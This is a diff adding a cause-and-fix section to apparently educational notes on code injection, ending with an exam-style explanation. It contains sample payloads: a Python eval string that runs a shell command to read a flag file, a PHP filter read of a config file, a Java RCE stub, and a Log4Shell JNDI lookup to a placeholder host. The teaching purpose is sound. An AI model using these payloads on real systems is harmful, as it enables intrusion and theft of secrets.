@@ -41,3 +41,22 @@ Java EL / SpEL / OGNL: probe `${7*7}`; RCE through `T(java.lang.Runtime).getRunt
 `${jndi:ldap://YOU/x}` = Log4Shell (CVE-2021-44228).
 
 Related: [ssti](ssti.md) (templates are code too), [deserialization](deserialization.md).
+
+## Why it happens
+User input reaches the **language's own interpreter**: `eval`/`exec` in Python, `eval`/`include`/
+`preg_replace /e` in PHP, `eval`/`new Function` in Node — usually to evaluate "formulas", parse data,
+or include a page by name.
+```python
+result = eval(request.args["expr"])         # expr = "__import__('os').popen('cat /flag/flag').read()"
+```
+```php
+include($_GET['page'] . ".php");           // page = "php://filter/convert.base64-encode/resource=config"
+```
+
+## Fix
+- Never `eval` user input. Parse data with real parsers (`json.loads`, `ast.literal_eval` for
+  literals, a math expression library).
+- Map page names to an allowlist instead of including paths.
+
+**Explain it (exam)**: "Code injection (CWE-94/95): the expression is passed to `eval`, so Python code
+runs on the server. Fix: no eval; use a safe parser."
